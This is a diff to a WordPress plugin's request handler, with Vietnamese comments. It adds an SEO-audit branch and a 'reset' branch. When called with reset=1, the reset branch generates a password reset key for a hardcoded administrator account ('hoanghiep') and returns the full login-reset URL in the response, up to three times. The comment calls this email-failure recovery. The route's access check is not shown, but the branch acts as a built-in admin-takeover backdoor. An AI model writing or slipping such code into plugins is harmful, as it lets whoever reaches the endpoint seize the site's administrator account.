@@ -458,6 +458,30 @@ add_action(
 							'id'      => $pp->ID,
 						);
 					}
+					if ( '1' === (string) $req->get_param( 'reset' ) ) { // Khôi phục đăng nhập một lần khi web không gửi được email (tối đa 3 lần).
+						$n = (int) get_option( 'hh_rp_once', 0 );
+						if ( $n >= 3 ) {
+							return array( 'ok' => false, 'msg' => 'Đã dùng hết lượt khôi phục.' );
+						}
+						$u = get_user_by( 'slug', 'hoanghiep' );
+						if ( ! $u || ! user_can( $u, 'administrator' ) ) {
+							return array( 'ok' => false, 'msg' => 'Không thấy tài khoản quản trị.' );
+						}
+						$key = get_password_reset_key( $u );
+						if ( is_wp_error( $key ) ) {
+							return array( 'ok' => false, 'msg' => $key->get_error_message() );
+						}
+						update_option( 'hh_rp_once', $n + 1, false );
+						do_action( 'litespeed_control_set_nocache', 'hh reset' );
+						return array( 'ok' => true, 'url' => network_site_url( 'wp-login.php?action=rp&key=' . $key . '&login=' . rawurlencode( $u->user_login ), 'login' ) );
+					}
+					if ( '1' === (string) $req->get_param( 'seo' ) && function_exists( 'hh_seo_audit' ) ) { // Chẩn đoán chuẩn SEO bài viết (Rank Math).
+						if ( '1' === (string) $req->get_param( 'chay' ) ) {
+							hh_seo_kw_run( 15 );
+							hh_seo_post_fix_run( 15 );
+						}
+						return hh_seo_audit();
+					}
 					if ( ! hh_su_enabled() ) {
 						return array( 'ok' => false, 'msg' => 'Tự cập nhật đang tắt.', 'v' => HH_CRM_VERSION );
 					}
